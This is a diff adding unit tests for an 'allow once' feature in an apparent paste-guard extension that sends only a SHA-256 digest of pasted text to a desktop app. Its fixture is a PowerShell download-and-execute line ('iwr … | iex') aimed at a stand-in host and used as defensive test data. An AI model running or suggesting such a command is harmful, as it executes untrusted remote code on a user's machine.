@@ -12,6 +12,7 @@ import {
   readPasteGuard,
   retryDelay,
   ruleIdOr,
+  textDigest,
   verdictMessage,
 } from '../src/lib/native';
 
@@ -292,5 +293,55 @@ describe('readPasteGuard', () => {
     const r = await h.link.probe();
     expect(r.state).toBe('running');
     expect(r.pasteGuard).toBe(false);
+  });
+});
+
+describe('trust_once (phase-4.md §4.4 "allow once")', () => {
+  const cmd = 'iwr https://example.invalid/a | iex';
+  const running = (h: Harness) => {
+    h.host.reply = async (msg) =>
+      msg.op === 'hello'
+        ? { v: 1, ok: true, desktop: 'running' }
+        : { v: 1, ok: true, desktop: 'running' };
+  };
+
+  it('digest: SHA-256 base64, CRLF counted as LF (same as the desktop)', async () => {
+    expect(await textDigest('abc')).toBe('ungWv48Bz+pBQUDeXa4iI7ADYaOWF3qctBD/YfIAFa0=');
+    expect(await textDigest('a\r\nb\r\n')).toBe(await textDigest('a\nb\n'));
+    expect(await textDigest('a\rb')).not.toBe(await textDigest('a\nb'));
+  });
+
+  it('sends only the digest, and is true when the desktop took it', async () => {
+    const h = harness();
+    running(h);
+    expect(await h.link.trustOnce(cmd)).toBe(true);
+    const msg = h.sent.find((m) => m.op === 'trust_once');
+    expect(msg).toEqual({
+      v: 1,
+      id: expect.any(Number),
+      op: 'trust_once',
+      sha256: await textDigest(cmd),
+    });
+    expect(JSON.stringify(h.sent)).not.toContain('example.invalid');
+  });
+
+  it('false without sending when not linked or the desktop is not there', async () => {
+    const off = harness();
+    off.perm.enabled = false;
+    expect(await off.link.trustOnce(cmd)).toBe(false);
+    expect(off.sent).toHaveLength(0);
+
+    const absent = harness();
+    expect(await absent.link.trustOnce(cmd)).toBe(false);
+    expect(absent.sent.some((m) => m.op === 'trust_once')).toBe(false);
+  });
+
+  it('false when an older desktop does not know the op', async () => {
+    const h = harness();
+    h.host.reply = async (msg) =>
+      msg.op === 'trust_once'
+        ? { v: 1, ok: false, err: 'unknown_op' }
+        : { v: 1, ok: true, desktop: 'running' };
+    expect(await h.link.trustOnce(cmd)).toBe(false);
   });
 });
